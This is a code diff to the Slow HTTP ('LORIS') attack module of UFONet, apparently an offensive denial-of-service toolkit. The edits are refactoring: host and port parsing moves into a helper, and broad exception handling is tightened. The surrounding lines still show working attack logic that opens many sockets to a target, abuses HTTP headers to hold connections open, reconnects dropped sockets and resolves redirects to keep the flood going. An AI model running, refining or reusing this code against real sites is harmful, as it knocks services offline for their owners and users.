@@ -11,22 +11,12 @@ Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
 import socket, random, ssl, re
 from urllib.parse import urlparse
+from core._target import target_host_port
 
 # UFONet Slow HTTP requests (LORIS) + [AI] WAF Detection
 def setupSocket(self, ip):
     method = random.choice(self.methods)
-    port = 80
-    if ip.startswith('http://'):
-       ip = ip.replace('http://','')
-       port = 80
-    elif ip.startswith('https://'):
-       ip = ip.replace('https://','')
-       port = 443
-    if ':' in ip and not ip.count(':') > 1:
-        host_part, port_part = ip.rsplit(':', 1)
-        if port_part.isdigit():
-            ip = host_part
-            port = int(port_part)
+    ip, port = target_host_port(ip)
     self.user_agent = random.choice(self.agents).strip()
     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     sock.settimeout(10)
@@ -50,7 +40,7 @@ def setupSocket(self, ip):
                 ip = re.findall(r'https?://(?:[-\w.]|(?:%[\da-fA-F]{2}))+', l)[0] # extract new redirect url
                 try:
                     ip = socket.gethostbyname(ip)
-                except:
+                except Exception:
                    try:
                        import dns.resolver
                        r = dns.resolver.Resolver()
@@ -59,9 +49,9 @@ def setupSocket(self, ip):
                        a = r.resolve(url.netloc, "A") # A record
                        for rd in a:
                            ip = str(rd)
-                   except:
+                   except Exception:
                        ip = target
-            except:
+            except Exception:
                 pass
         else:
             self.wafs_file = "core/txt/wafs.txt" # set source path to retrieve 'wafs'
@@ -69,7 +59,7 @@ def setupSocket(self, ip):
                 f = open(self.wafs_file)
                 wafs = f.readlines()
                 f.close()
-            except:
+            except Exception:
                 wafs = "broken!"
             sep = "##"
             for w in wafs:
@@ -91,7 +81,7 @@ def tractor(self, ip, requests):
             try:
                 sock, ip = setupSocket(self, ip)
                 print("[Info] [AI] [LORIS] Firing 'tractor beam' ["+str(n)+"] -> [CONNECTED!]")
-            except:
+            except Exception:
                 print("[Error] [AI] [LORIS] Failed to engage with 'tractor beam' ["+str(n)+"]")
             self.sockets.append(sock)
         while True: # try to abuse HTTP Headers
@@ -105,7 +95,7 @@ def tractor(self, ip, requests):
                 sock, ip = setupSocket(self, ip)
                 if sock:
                     self.sockets.append(sock)
-    except:
+    except Exception:
         if self.warn_flag == False:
             print("[Error] [AI] [LORIS] Failing to engage... -> Is still target online? -> [Checking!]")
         else:
@@ -128,7 +118,7 @@ class LORIS(object):
         print("[Info] [AI] Slow HTTP requests (LORIS) is ready to fire: [" , requests, "tractor beams ]")
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -137,6 +127,6 @@ class LORIS(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         tractor(self, ip, requests) # attack with LORIS using threading
